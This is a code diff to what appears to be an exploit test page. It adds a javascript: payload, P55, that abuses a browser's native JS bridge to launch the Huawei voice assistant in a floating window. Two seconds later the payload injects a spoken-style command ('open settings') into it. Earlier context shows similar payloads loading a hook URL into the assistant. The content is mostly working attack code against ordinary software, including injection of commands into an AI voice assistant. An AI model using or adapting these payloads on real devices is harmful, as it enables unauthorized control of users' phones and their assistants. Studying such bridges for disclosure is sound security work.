@@ -58,6 +58,7 @@
 <a id="p52" href="#">P52</a>
 <a id="p53" href="#">P53</a>
 <a id="p54" href="#">P54</a>
+<a id="p55" href="#">P55</a>
 
 <h3>G 按钮</h3>
 <button id="b1">Q1</button>
@@ -166,6 +167,16 @@ P.p54 = 'javascript:document.write(111);'
       + codes('&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&parameters='
               + JSON.stringify({ page: 'CustomWebPage', url: HOOK }))
       + ',' + codes('cct') + ')';
+
+// P55 一步完成：悬浮窗启动（windowMode=floating）+ 2 秒后语音指令注入（startmode=recognize）
+P.p55 = 'javascript:document.write(111);'
+      + 'window._localWebNative.openH5UrlByHwBrowser('
+      + codes('&pkg=com.huawei.hmos.vassistant&abilityName=VoiceAbility&windowMode=floating')
+      + ',' + codes('cct') + ');'
+      + 'setTimeout(function(){'
+      + 'window._localWebNative.openH5UrlByHwBrowser('
+      + codes('&text=打开设置') + ',' + codes('recognize') + ')'
+      + '},2000)';
 
 Object.keys(P).forEach(function (k) {
   var el = document.getElementById(k);
